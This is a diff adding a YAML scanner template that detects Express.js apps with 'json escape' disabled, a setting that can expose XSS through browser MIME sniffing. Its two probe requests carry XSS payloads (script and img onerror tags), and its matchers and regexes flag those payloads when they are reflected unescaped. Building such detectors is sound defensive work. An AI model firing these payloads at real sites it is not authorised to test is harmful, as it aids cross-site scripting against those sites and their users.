@@ -1,0 +1,80 @@
+id: express-json-escape-disabled
+
+info:
+  name: Express.js JSON Escape Disabled - XSS via HTML Sniffing
+  author: security-researcher
+  severity: medium
+  description: |
+    Express.js has 'json escape' setting DISABLED by default.
+    The JSON escape feature (lib/response.js:1036-1050) escapes <, >, and & characters
+    to prevent HTML sniffing attacks, but it must be explicitly enabled.
+
+    When disabled, if a JSON response contains user-controlled data with HTML characters,
+    browsers may incorrectly detect it as HTML and execute embedded scripts.
+
+    Default: app.get('json escape') returns undefined (disabled)
+    To enable: app.enable('json escape')
+
+    This can lead to XSS attacks when:
+    1. JSON responses contain user input with HTML tags
+    2. Content-Type detection is bypassed
+    3. Browser performs MIME sniffing
+  reference:
+    - https://github.com/expressjs/express/blob/master/lib/response.js#L1029-1053
+    - https://blog.mozilla.org/security/2017/01/03/preventing-xss-via-content-type-sniffing/
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N
+    cvss-score: 4.7
+    cwe-id: CWE-79
+  metadata:
+    max-request: 2
+  tags: express,xss,json,misconfig,html-sniffing
+
+http:
+  - raw:
+      - |
+        GET /api/user?name=<script>alert(1)</script> HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+        User-Agent: Mozilla/5.0
+
+      - |
+        POST /api/data HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {"input": "<img src=x onerror=alert(1)>"}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: header
+        words:
+          - "application/json"
+          - "text/javascript"
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - "<script>"
+          - "<img"
+          - "onerror"
+          - "onclick"
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - "\\u003c"
+          - "\\u003e"
+          - "\\u0026"
+        negative: true
+
+    extractors:
+      - type: regex
+        part: body
+        regex:
+          - '<[^>]*script[^>]*>'
+          - '<[^>]*on\w+\s*='
